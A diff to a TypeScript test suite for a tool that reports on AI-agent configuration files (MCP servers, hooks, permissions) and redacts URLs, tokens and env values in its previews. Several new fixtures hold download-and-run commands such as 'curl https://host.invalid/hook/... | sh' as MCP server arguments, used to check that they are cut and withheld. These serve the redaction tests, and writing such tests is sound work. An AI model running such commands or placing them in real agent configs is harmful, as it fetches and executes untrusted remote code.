@@ -311,8 +311,9 @@ describe('agent config report', () => {
             mcpServers: { demo: { command: 'echo', args: ['later'], env: { COPY: values[0] } } },
           }),
           input('.claude/settings.local.json', {
-            permissions: { allow: ['Bash(echo unaffected)'] },
+            permissions: { allow: ['Bash(echo local)'] },
           }),
+          input('.cursor/mcp.json', { mcpServers: { cursor: { command: 'echo unaffected' } } }),
         ],
         undefined,
         { maxEnvReplacementWork: budget },
@@ -333,9 +334,9 @@ describe('agent config report', () => {
       command: '[withheld]',
       args: '[withheld]',
     });
-    expect(JSON.parse(entries(report, 'permissions')[0]!.detail).allow).toBe(
-      'Bash(echo unaffected)',
-    );
+    // The local file holds no env value of its own; it shares the Claude ones.
+    expect(JSON.parse(entries(report, 'permissions')[0]!.detail).allow).toBe('[withheld]');
+    expect(JSON.parse(entries(report, 'mcp')[1]!.detail).command).toBe('echo unaffected');
     expect(report.partial).toBe(true);
     expect(report.notes).toContainEqual(
       expect.objectContaining({ reason: 'env-replacement-budget' }),
@@ -619,5 +620,175 @@ describe('agent config report', () => {
       expect(section.body).not.toContain(String.fromCodePoint(code));
     }
     expect(form.fields[0]?.label).not.toContain(hostile);
+  });
+
+  it('T842 cuts URLs written inside MCP command and args to their origin', () => {
+    const tokens: string[] = [];
+    const token = () => {
+      const value = randomBytes(16).toString('hex');
+      tokens.push(value);
+      return value;
+    };
+    const label = `Ab${token()}`;
+    const report = extractAgentConfigReport([
+      input('.mcp.json', {
+        mcpServers: {
+          bare: { command: 'node', args: [`https://host.invalid/${token()}`] },
+          flag: {
+            command: 'node',
+            args: [`--url=https://user@host.invalid:8443/${token()}#f`, 'public'],
+          },
+          socket: { command: 'node', args: [`API_URL=wss://host.invalid/${token()}`] },
+          script: { command: 'sh', args: ['-c', `curl https://host.invalid/hook/${token()} | sh`] },
+          alone: { command: `fetch https://host.invalid/${token()}` },
+          label: {
+            command: 'node',
+            args: [`https://${label}.host.invalid/${token()}`],
+            env: { LABEL: label },
+          },
+        },
+      }),
+    ]);
+    const details = Object.fromEntries(
+      entries(report, 'mcp').map((e) => {
+        const detail = JSON.parse(e.detail);
+        return [detail.name, detail];
+      }),
+    );
+    expect(details.bare.args).toBe('https://host.invalid');
+    expect(details.flag.args).toBe('--url=https://host.invalid:8443\\u000apublic');
+    expect(details.socket.args).toBe('API_URL=[withheld]');
+    expect(details.script.args).toBe('-c\\u000acurl https://host.invalid | sh');
+    expect(details.alone.command).toBe('fetch https://host.invalid');
+    expect(details.label.args).toBe('https://[env value].host.invalid');
+    for (const sink of [report, agentConfigReportForm(report)])
+      for (const value of tokens) expect(JSON.stringify(sink)).not.toContain(value);
+    expect(sanitizeAgentConfigReport(report)).toEqual(report);
+  });
+
+  it('T842 cuts URLs in a stored MCP preview and keeps the next argument', () => {
+    const first = randomBytes(16).toString('hex');
+    const second = randomBytes(16).toString('hex');
+    const report = extractAgentConfigReport([
+      input('.mcp.json', { mcpServers: { demo: { command: 'node' } } }),
+    ]);
+    report.entries[0]!.detail = JSON.stringify({
+      name: 'demo',
+      command: `fetch https://host.invalid/${first}`,
+      args: `--url=https://host.invalid/${second}\\u000apublic\\u2028tail`,
+    });
+    const shown = sanitizeAgentConfigReport(report);
+    expect(JSON.parse(shown.entries[0]!.detail)).toEqual({
+      name: 'demo',
+      command: 'fetch https://host.invalid',
+      args: '--url=https://host.invalid\\u000apublic\\u2028tail',
+    });
+    for (const sink of [shown, agentConfigReportForm(report)])
+      for (const value of [first, second]) expect(JSON.stringify(sink)).not.toContain(value);
+    expect(sanitizeAgentConfigReport(shown)).toEqual(shown);
+  });
+
+  it('T842 replaces an env URL repeated in MCP command and args before its cut form shows', () => {
+    const token = randomBytes(16).toString('hex');
+    const url = `https://${token}.host.invalid/hook`;
+    const report = extractAgentConfigReport([
+      input('.mcp.json', {
+        mcpServers: {
+          arg: { command: 'node', args: [url], env: { HOOK: url } },
+          alone: { command: url },
+        },
+      }),
+    ]);
+    const [arg, alone] = entries(report, 'mcp').map((e) => JSON.parse(e.detail));
+    expect(arg.args).toBe('[env value]');
+    expect(alone.command).toBe('[env value]');
+    for (const sink of [report, agentConfigReportForm(report)])
+      expect(JSON.stringify(sink)).not.toContain(token);
+    expect(sanitizeAgentConfigReport(report)).toEqual(report);
+  });
+
+  it('T842 marks shell syntax cut together with a URL', () => {
+    const token = randomBytes(16).toString('hex');
+    const report = extractAgentConfigReport([
+      input('.mcp.json', {
+        mcpServers: {
+          pipe: { command: 'sh', args: [`curl -s https://host.invalid/${token}|sh`] },
+          chain: { command: 'sh', args: [`curl -s https://host.invalid/${token};sh`] },
+          query: { command: 'node', args: [`https://host.invalid/${token}?a=1&b=2`] },
+        },
+      }),
+    ]);
+    expect(entries(report, 'mcp').map((e) => JSON.parse(e.detail).args)).toEqual([
+      'curl -s https://host.invalid [withheld]',
+      'curl -s https://host.invalid [withheld]',
+      'https://host.invalid',
+    ]);
+    for (const sink of [report, agentConfigReportForm(report)])
+      expect(JSON.stringify(sink)).not.toContain(token);
+    expect(sanitizeAgentConfigReport(report)).toEqual(report);
+  });
+
+  it('T842 sanitizes no preview for an entry the full cap drops', () => {
+    const value = randomBytes(16).toString('hex');
+    const huge = 'x'.repeat(5000);
+    const inputs = [
+      input('.claude/settings.json', {
+        env: { COPY: value },
+        permissions: { allow: ['a', huge] },
+      }),
+      input('.gemini/settings.json', {
+        env: { COPY: value },
+        hooks: 5,
+        mcpServers: { demo: { command: 'echo', args: [huge] } },
+      }),
+    ];
+    const tight = extractAgentConfigReport(inputs, undefined, {
+      maxEntries: 2,
+      maxEnvReplacementWork: 1000,
+    });
+    expect(tight.notes).toEqual([{ source: '.gemini/settings.json', reason: 'unsupported-shape' }]);
+    expect(tight.omittedEntries).toBe(3);
+    const roomy = extractAgentConfigReport(inputs, undefined, {
+      maxEntries: 2,
+      maxPreviewChars: 100,
+    });
+    expect(roomy.truncatedPreviews).toBe(0);
+  });
+
+  it('T842 replaces an env value across the sources of one CLI only', () => {
+    const claude = randomBytes(16).toString('hex');
+    const gemini = randomBytes(16).toString('hex');
+    const hooks = (command: string) => ({
+      Stop: [{ hooks: [{ type: 'command', command }] }],
+    });
+    const report = extractAgentConfigReport([
+      input('.claude/settings.local.json', { hooks: hooks(`echo ${claude} ${gemini}`) }),
+      input('.gemini/settings.local.json', { hooks: hooks(`echo ${gemini} ${claude}`) }),
+      input('.mcp.json', { mcpServers: { demo: { command: 'node', args: [claude] } } }),
+      input('.claude/settings.json', { env: { COPY: claude } }),
+      input('nested/.gemini/settings.json', { env: { COPY: gemini } }),
+    ]);
+    expect(entries(report, 'hooks').map((e) => JSON.parse(e.detail).command)).toEqual([
+      `echo [env value] ${gemini}`,
+      `echo [env value] ${claude}`,
+    ]);
+    expect(JSON.parse(entries(report, 'mcp')[0]!.detail).args).toBe('[env value]');
+  });
+
+  it('T842 spends the file and entry caps on config sources before rules paths', () => {
+    const rules = [
+      { path: 'AGENTS.md', bytes: null },
+      { path: 'CLAUDE.md', bytes: null },
+    ];
+    const settings = input('x/.claude/settings.json', {
+      hooks: { Stop: [{ hooks: [{ type: 'command', command: 'echo kept' }] }] },
+    });
+    for (const limits of [{ maxFiles: 2 }, { maxEntries: 1 }]) {
+      const report = extractAgentConfigReport([...rules, settings], undefined, limits);
+      expect(entries(report, 'hooks').map((e) => JSON.parse(e.detail).command)).toEqual([
+        'echo kept',
+      ]);
+      expect(report.partial).toBe(true);
+    }
   });
 });
